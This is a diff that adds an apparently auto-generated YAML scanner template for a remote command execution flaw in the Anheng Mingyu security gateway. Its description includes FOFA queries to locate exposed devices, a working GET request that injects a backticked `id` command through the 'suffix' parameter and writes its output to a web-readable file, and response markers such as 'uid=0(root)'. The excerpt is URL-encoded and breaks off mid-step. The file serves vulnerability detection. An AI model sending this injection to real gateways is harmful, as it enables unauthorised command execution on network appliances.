@@ -1,0 +1,132 @@
+Id:
+VulnIde: 'vuln-Tss-5128'
+Name: '安恒-明御安全网关远程命令执行漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/frrgkquigh.txt'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_9_3) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/35.0.1916.47 Safari/537.36
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】安恒-明御安全网关远程命令执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch1%3E安恒-明御安全网关远程命令执行漏洞%3C/h1%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718528668928240.png" alt="image"%3E%3C/p%3E
+  %3Ch1%3Efofa%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E
+  body="/webui/?g=page_frame_login_vldcode&vldcode=" && title=="下一代防火墙"
+  或者
+  body="/webui/images/basic/login/" && title=="明御安全网关"
+  %3C/pre%3E
+  %3Ch1%3E漏洞复现%3C/h1%3E
+  %3Cp%3E第一步、向目标发送如下请求数据包，在目标主机上执行id命令，并将执行结果写入frrgkquigh.txt文件%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /webui/?g=aaa_portal_auth_local_submit&bkg_flag=0&suffix=%60id+%3E/usr/local/webui/frrgkquigh.txt%60 HTTP/1.1
+  Host: xx.xx.xx.xx:9099
+  User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_9_3) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/35.0.1916.47 Safari/537.36
+  %3C/pre%3E
+  %3Cp%3E响应内容如下，表示命令执行成功%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EHTTP/1.1 200 OK
+  P3p: CP="IDC DSP COR ADM DEVi TAIi PSA PSD IVAi IVDi CONi HIS OUR IND CNT"
+  Content-Type: text/html
+  Date: Thu, 07 Sep 2023 04:48:29 GMT
+  Pragma: no-cache
+  Cache-Control: private
+  Server: lighttpd/1.4.39
+  Set-Cookie: USGSESSID=718870294b15575bd0a52c1db6955da9; path=/; HttpOnly
+  Expires: Thu, 19 Nov 1981 08:52:00 GMT
+   {"success":"local_logo"}
+  %3C/pre%3E
+  %3Cp%3E第二步，请求
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-7284）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=107284
+  https://www.yuque.com/lemonlove7/wiki/kl3y07w7r7h5dclv
+  https://www.yuque.com/lemonlove7/wiki/kl3y07w7r7h5dclv%3C/a%3E%3C/p%3E
+  https://poc.xsssql.com/ueditor/php/upload/image/20240616/1718528668928240.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 安恒-明御安全网关远程命令执行漏洞
+    Description: |
+      【语料描述】安恒-明御安全网关远程命令执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch1%3E安恒-明御安全网关远程命令执行漏洞%3C/h1%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240616/1718528668928240.png" alt="image"%3E%3C/p%3E
+      %3Ch1%3Efofa%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E
+      body="/webui/?g=page_frame_login_vldcode&vldcode=" && title=="下一代防火墙"
+      或者
+      body="/webui/images/basic/login/" && title=="明御安全网关"
+      %3C/pre%3E
+      %3Ch1%3E漏洞复现%3C/h1%3E
+      %3Cp%3E第一步、向目标发送如下请求数据包，在目标主机上执行id命令，并将执行结果写入frrgkquigh.txt文件%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /webui/?g=aaa_portal_auth_local_submit&bkg_flag=0&suffix=%60id+%3E/usr/local/webui/frrgkquigh.txt%60 HTTP/1.1
+      Host: xx.xx.xx.xx:9099
+      User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_9_3) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/35.0.1916.47 Safari/537.36
+      %3C/pre%3E
+      %3Cp%3E响应内容如下，表示命令执行成功%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EHTTP/1.1 200 OK
+      P3p: CP="IDC DSP COR ADM DEVi TAIi PSA PSD IVAi IVDi CONi HIS OUR IND CNT"
+      Content-Type: text/html
+      Date: Thu, 07 Sep 2023 04:48:29 GMT
+      Pragma: no-cache
+      Cache-Control: private
+      Server: lighttpd/1.4.39
+      Set-Cookie: USGSESSID=718870294b15575bd0a52c1db6955da9; path=/; HttpOnly
+      Expires: Thu, 19 Nov 1981 08:52:00 GMT
+       {"success":"local_logo"}
+      %3C/pre%3E
+      %3Cp%3E第二步，请求
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-7284）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-7284)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-7284). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
